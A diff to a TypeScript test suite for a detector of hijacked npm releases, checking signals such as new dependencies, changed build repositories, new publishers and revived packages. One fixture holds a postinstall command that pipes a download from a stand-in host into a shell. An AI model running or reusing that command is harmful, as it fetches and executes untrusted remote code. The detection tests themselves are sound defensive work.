@@ -2,7 +2,8 @@ import assert from 'node:assert/strict';
 import { describe, it } from 'node:test';
 
 import type { RegistryFacts, VersionFacts } from '../../src/registry/registry.ts';
-import { hijackSignals, preview, signalScore } from '../../src/registry/signals.ts';
+import { hijackSignals, preview } from '../../src/registry/signals.ts';
+import { hijackOf } from '../../src/tiers.ts';
 
 const NOW = new Date('2026-12-20T12:00:00Z');
 const v = (over: Partial<VersionFacts> = {}): VersionFacts => ({
@@ -14,7 +15,7 @@ const v = (over: Partial<VersionFacts> = {}): VersionFacts => ({
 const texts = (f: RegistryFacts) => hijackSignals(f, NOW, 72).map((s) => `${s.text} +${s.points}`);
 
 describe('hijackSignals', () => {
-  it('scores the classic takeover pattern and caps it at 100', () => {
+  it('rates the classic takeover pattern', () => {
     const facts: RegistryFacts = {
       publishedAt: '2026-12-20T09:00:00Z',
       current: v({ version: '1.0.1', hasInstallScript: true, unpackedSize: 720_000 }),
@@ -27,7 +28,7 @@ describe('hijackSignals', () => {
       'no provenance (1.0.0 had it) +30',
       'size x18 (39 KB -> 703 KB) +25',
     ]);
-    assert.equal(signalScore(hijackSignals(facts, NOW, 72)), 100);
+    assert.equal(hijackOf(hijackSignals(facts, NOW, 72))?.level, 'suspect');
   });
 
   it('counts a personal token after CI once, not with missing provenance', () => {
@@ -120,13 +121,35 @@ describe('takeover signals from dependencies, publisher and provenance', () => {
     assert.deepEqual(texts(facts), ['new dependency since 3.3.5: flatmap-stream +25']);
   });
 
-  it('lets a breaking release add dependencies', () => {
+  it('flags one in a breaking release too, which the old score did not count', () => {
     const bump = (from: string, to: string) =>
       texts({ current: v({ version: to, dependencies: ['x'] }), previous: v({ version: from }) });
-    assert.deepEqual(bump('1.4.0', '2.0.0'), []);
-    assert.deepEqual(bump('0.1.0', '0.2.0'), []);
+    assert.deepEqual(bump('1.4.0', '2.0.0'), ['new dependency since 1.4.0: x +0']);
+    assert.deepEqual(bump('0.1.0', '0.2.0'), ['new dependency since 0.1.0: x +0']);
     assert.deepEqual(bump('0.1.0', '0.1.1'), ['new dependency since 0.1.0: x +25']);
     assert.deepEqual(texts({ current: v({ dependencies: ['x'] }) }), [], 'a first release has no previous');
+    assert.deepEqual(bump('1.4.0', 'next'), ['new dependency since 1.4.0: x +0'], 'not semver: no reason to stay silent');
+  });
+
+  it('fails a breaking release that adds a dependency and has a new publisher, but not on the dependency alone', () => {
+    const facts: RegistryFacts = {
+      current: v({ version: '2.0.0', dependencies: ['x'] }),
+      previous: v({ version: '1.4.0' }),
+    };
+    const level = (f: RegistryFacts) => hijackOf(hijackSignals(f, NOW, 72))?.level;
+    assert.equal(level(facts), 'review');
+    assert.equal(level({ ...facts, newPublisher: true }), 'suspect');
+  });
+
+  it('takes a new dependency for growth in a breaking release or a new package, and for a fact of its own otherwise', () => {
+    const group = (from: string, to: string, packageDays?: number) =>
+      hijackSignals({ current: v({ version: to, dependencies: ['x'] }), previous: v({ version: from }), ...(packageDays !== undefined && { packageDays }) }, NOW, 72)
+        .find((s) => s.code === 'new-dependency')?.group;
+    assert.equal(group('1.4.0', '1.4.1'), 'dependency');
+    assert.equal(group('1.4.0', '1.5.0'), 'dependency');
+    assert.equal(group('1.4.0', '2.0.0'), 'growth');
+    assert.equal(group('1.4.0', '1.4.1', 29), 'growth');
+    assert.equal(group('1.4.0', '1.4.1', 30), 'dependency');
   });
 
   it('names three new dependencies and counts the rest', () => {
@@ -152,13 +175,46 @@ describe('takeover signals from dependencies, publisher and provenance', () => {
     assert.deepEqual(texts(same), []);
   });
 
+  it('knows a renamed repository by its id, one with another owner, and a name registered again', () => {
+    const run = (before: [string, string?, string?], now: [string, string?, string?], workflow = 'release.yml') => {
+      const built = ([repository, repositoryId, ownerId]: [string, string?, string?], file: string) => ({
+        repository,
+        workflow: file,
+        ...(repositoryId !== undefined && { repositoryId }),
+        ...(ownerId !== undefined && { ownerId }),
+      });
+      return texts({
+        current: v({ version: '1.0.1', provenance: true, provenanceSource: built(now, workflow) }),
+        previous: v({ provenance: true, provenanceSource: built(before, 'release.yml') }),
+      });
+    };
+    assert.deepEqual(run(['github.com/acme/lib', '7'], ['github.com/acme/orm', '7']), [], 'renamed');
+    assert.deepEqual(run(['github.com/acme/lib', '7', '1'], ['github.com/acme-org/lib', '7', '1']), [], 'the owner was renamed');
+    // Somebody else controls it now: sold, handed over, or taken.
+    const moved = ['built from github.com/other/lib (release.yml); 1.0.0 came from github.com/acme/lib (release.yml), the same repository under another owner +30'];
+    assert.deepEqual(run(['github.com/acme/lib', '7', '1'], ['github.com/other/lib', '7', '2']), moved);
+    assert.deepEqual(run(['github.com/acme/lib', '7', '1'], ['github.com/other/lib', '7']), moved, 'without the id of an owner, the name tells');
+    // What the check is for: another repository, whatever its name, or a new workflow in the old one.
+    assert.deepEqual(run(['github.com/acme/lib', '7'], ['github.com/evil/lib', '8']), [
+      'built from github.com/evil/lib (release.yml); 1.0.0 came from github.com/acme/lib (release.yml) +30',
+    ]);
+    assert.deepEqual(run(['github.com/acme/lib', '7'], ['github.com/acme/lib', '8']), [
+      'built from github.com/acme/lib (release.yml); 1.0.0 came from github.com/acme/lib (release.yml), another repository that had the same name +30',
+    ]);
+    assert.equal(run(['github.com/acme/lib', '7'], ['github.com/acme/orm', '7'], 'evil.yml').length, 1);
+    // An id counts only on the same host, and only when both builds have one.
+    assert.equal(run(['github.com/acme/lib', '7'], ['git.evil.example/acme/lib', '7']).length, 1);
+    assert.equal(run(['github.com/acme/lib', '7'], ['github.com/evil/lib']).length, 1);
+    assert.deepEqual(run(['github.com/acme/lib'], ['github.com/acme/lib', '7']), []);
+  });
+
   it('fails suspect on the event-stream pattern: a new dependency from a new publisher', () => {
     const facts: RegistryFacts = {
       newPublisher: true,
       current: v({ version: '3.3.6', dependencies: ['flatmap-stream'] }),
       previous: v({ version: '3.3.5' }),
     };
-    assert.equal(signalScore(hijackSignals(facts, NOW, 72)), 50);
+    assert.equal(hijackOf(hijackSignals(facts, NOW, 72))?.level, 'suspect');
   });
 });
 
@@ -196,9 +252,9 @@ describe('revival, burst and risky install scripts', () => {
       'published 2 h ago +20',
       'install script postinstall "curl -s https://x.example/i.sh | sh" (pipes a download into a shell, unchanged since 1.0.0) +0',
     ]);
-    assert.equal(signalScore(hijackSignals(facts, NOW, 72)), 20);
+    assert.equal(hijackOf(hijackSignals(facts, NOW, 72))?.level, 'review');
     const rewritten = { ...facts, riskyScripts: [{ ...facts.riskyScripts?.[0], unchanged: undefined } as NonNullable<RegistryFacts['riskyScripts']>[number]] };
-    assert.equal(signalScore(hijackSignals(rewritten, NOW, 72)), 50, 'an existing hook rewritten into a payload still fails');
+    assert.equal(hijackOf(hijackSignals(rewritten, NOW, 72))?.level, 'suspect', 'an existing hook rewritten into a payload still fails');
   });
 
   it('fails suspect on the coa 2.0.3 pattern: a fresh release after years, with a new install script', () => {
@@ -211,11 +267,11 @@ describe('revival, burst and risky install scripts', () => {
     };
     const signals = hijackSignals(facts, NOW, 72);
     assert.deepEqual(signals.map((s) => s.code), ['fresh', 'new-install-script', 'dormant-revived']);
-    assert.equal(signalScore(signals), 80);
+    assert.equal(hijackOf(signals)?.level, 'suspect');
   });
 
   it('does not fail suspect on a burst of fresh releases alone', () => {
-    assert.equal(signalScore(hijackSignals({ publishedAt: '2026-12-20T10:00:00Z', burst: 3 }, NOW, 72)), 35);
+    assert.equal(hijackOf(hijackSignals({ publishedAt: '2026-12-20T10:00:00Z', burst: 3 }, NOW, 72))?.level, 'review');
   });
 });
 
